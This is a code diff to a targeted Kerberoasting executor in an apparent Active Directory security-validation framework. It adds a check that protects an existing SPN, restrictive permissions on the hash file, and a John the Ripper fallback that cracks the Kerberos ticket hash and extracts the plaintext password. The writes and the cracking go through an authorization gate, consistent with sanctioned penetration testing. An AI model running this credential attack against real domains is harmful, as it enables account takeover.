@@ -28,6 +28,7 @@ from __future__ import annotations
 from .. import netresolve
 
 import re
+import os
 from pathlib import Path
 from typing import Any, Optional
 
@@ -118,7 +119,8 @@ class TargetedKerberoastExecutor(ValidationExecutor):
 
     # ---------------------------------------------------------------- params
     def param_specs(self, ctx: ExecutorContext, finding) -> list[ParamSpec]:
-        victim = (finding.entity or {}).get("principal") or ""
+        entity = finding.entity or {}
+        victim = entity.get("principal") or entity.get("victim") or ""
         return [
             ParamSpec(
                 name="victim", kind="free",
@@ -241,6 +243,28 @@ class TargetedKerberoastExecutor(ValidationExecutor):
         if confirmed is None:
             errors.append("advisory:targeted_kerberoast_unconfirmed_attempting_anyway")
 
+        # Clearing the attribute on rollback would erase a pre-existing SPN.
+        # Require a successful account read and an empty baseline before write.
+        baseline_argv = ["nxc", "ldap", dc, *_nxc_auth_flags(cfg),
+                         "--query", f"(sAMAccountName={victim_short})",
+                         "sAMAccountName servicePrincipalName"]
+        baseline = ctx.runner.run(baseline_argv, timeout=cfg.tool_timeout_s)
+        baseline_text = (baseline.stdout or "") + (baseline.stderr or "")
+        baseline_ok = (_account_read_ok(baseline, baseline_text)
+                       and bool(re.search(
+                           r"\bsAMAccountName[ \t]*:[ \t]*" + re.escape(victim_short)
+                           + r"(?:[ \t]|$)", baseline_text, re.I | re.M)))
+        existing_spn = bool(re.search(
+            r"\bservicePrincipalName[ \t]*:[ \t]*\S[^\r\n]*", baseline_text, re.I))
+        record("check_spn_baseline", baseline_argv, baseline,
+               baseline_ok and not existing_spn,
+               note="empty baseline" if baseline_ok and not existing_spn
+               else "pre-existing SPN" if existing_spn else "baseline unreadable")
+        if not baseline_ok or existing_spn:
+            errors.append("existing_spn_preserved" if existing_spn
+                          else "spn_baseline_unverified")
+            return finish(None, False)
+
         # 2) gate the SPN write -------------------------------------------------
         verdict = ctx.authorizer.authorize("targeted_kerberoast_write_spn",
                                            {"victim": victim, "spn": spn})
@@ -282,7 +306,10 @@ class TargetedKerberoastExecutor(ValidationExecutor):
             errors.append("roast_no_hash")
             return finish(None, False)
         hashfile = out_dir / f"targeted_kerberoast_{victim_short}.hash"
-        hashfile.write_text("\n".join(hashes) + "\n", encoding="utf-8")
+        fd = os.open(hashfile, os.O_WRONLY | os.O_CREAT | os.O_TRUNC, 0o600)
+        with os.fdopen(fd, "w", encoding="utf-8") as stream:
+            os.fchmod(stream.fileno(), 0o600)
+            stream.write("\n".join(hashes) + "\n")
 
         # 5) gate the offline crack (reuses roast.py's op name for policy
         #    continuity) ------------------------------------------------------
@@ -306,11 +333,25 @@ class TargetedKerberoastExecutor(ValidationExecutor):
                     "--potfile-path", str(potfile), "--outfile-format", "2", "--quiet"]
         res_show = ctx.runner.run(show_argv, timeout=cfg.tool_timeout_s, cwd=str(out_dir))
         plaintext = self._first_plaintext(res_show.stdout or "")
+        selected_argv, selected_res = crack_argv, res
+        if not plaintext and len(hashes) == 1:
+            john_pot = out_dir / f"targeted_kerberoast_{victim_short}.john.pot"
+            john_argv = ["john", "--format=krb5tgs", f"--wordlist={wordlist}",
+                         f"--pot={john_pot}", str(hashfile)]
+            john_res = ctx.runner.run(john_argv, timeout=cfg.tool_timeout_s,
+                                      cwd=str(out_dir))
+            john_show_argv = ["john", "--show", "--format=krb5tgs",
+                              f"--pot={john_pot}", str(hashfile)]
+            john_show = ctx.runner.run(john_show_argv, timeout=cfg.tool_timeout_s,
+                                       cwd=str(out_dir))
+            plaintext = self._john_plaintext(john_show.stdout or "")
+            selected_argv, selected_res = john_argv, john_res
         if plaintext:
             artifact["_reveal"].append(SecretReveal(self.technique, "password", victim, plaintext))
         crack_ok = bool(plaintext)
-        record("crack", crack_argv, res, crack_ok,
-              note="cracked" if crack_ok else "not cracked")
+        record("crack", selected_argv, selected_res, crack_ok,
+              note=("cracked via john" if selected_argv is not crack_argv else "cracked")
+              if crack_ok else "not cracked")
         if not crack_ok:
             errors.append("crack_failed")
             return finish(None, False)
@@ -342,6 +383,15 @@ class TargetedKerberoastExecutor(ValidationExecutor):
             if line.strip():
                 return line.rstrip("\n")
         return None
+
+    @staticmethod
+    def _john_plaintext(show_stdout: str) -> Optional[str]:
+        lines = [line for line in show_stdout.splitlines() if line.strip()]
+        if (len(lines) != 2 or not re.fullmatch(
+                r"1 password hash cracked, 0 left", lines[1].strip())
+                or ":" not in lines[0]):
+            return None
+        return lines[0].split(":", 1)[1] or None
 
     # ---------------------------------------------------------------- composition (C)
     def produced(self, ctx, finding, params, artifact) -> list[Capability]:
